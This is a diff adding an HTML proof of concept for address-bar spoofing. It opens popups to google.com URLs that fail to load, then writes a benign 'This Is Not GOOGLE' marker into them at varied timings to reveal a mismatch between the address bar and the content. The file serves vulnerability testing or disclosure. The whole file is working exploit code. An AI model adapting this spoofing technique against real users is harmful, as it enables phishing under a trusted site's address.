@@ -1,0 +1,33 @@
+<!DOCTYPE HTML>
+<html><head><meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Address Bar Spoof PoC v3</title></head>
+<body>
+<h2>Address Bar Spoof PoC v3</h2>
+<button data-v="http://www.google.com:800">A. http closed port (v2 kamu)</button>
+<button data-v="https://www.google.com:800">B. https closed port</button>
+<button data-v="https://www.google.com/csi">C. google.com/csi (204)</button>
+<button data-v="https://www.google.com:81">D. https :81</button>
+<pre id="log"></pre>
+<script>
+var MARK = "<h1 style='color:red;font-family:system-ui'>This Is Not GOOGLE !</h1>" +
+           "<p style='font-family:system-ui'>Benign marker. Bar vs content mismatch = vulnerable.</p>";
+function log(m){ document.getElementById('log').textContent += m + "\n"; }
+document.querySelectorAll('button').forEach(function(btn){
+  btn.onclick = function(){
+    log("open " + btn.dataset.v);
+    var t = window.open(btn.dataset.v, 'w' + Date.now());
+    if (!t) { log("popup blocked"); return; }
+    [0,10,25,50,100,200,350,500,750,1000,1500,2000,3000].forEach(function(d){
+      setTimeout(function(){
+        try {
+          t.document.open(); t.document.write(MARK); t.document.close();
+          t.stop();
+          log(d + "ms write OK");
+        } catch(e) { log(d + "ms blocked: " + e.name); }
+      }, d);
+    });
+  };
+});
+</script>
+</body></html>
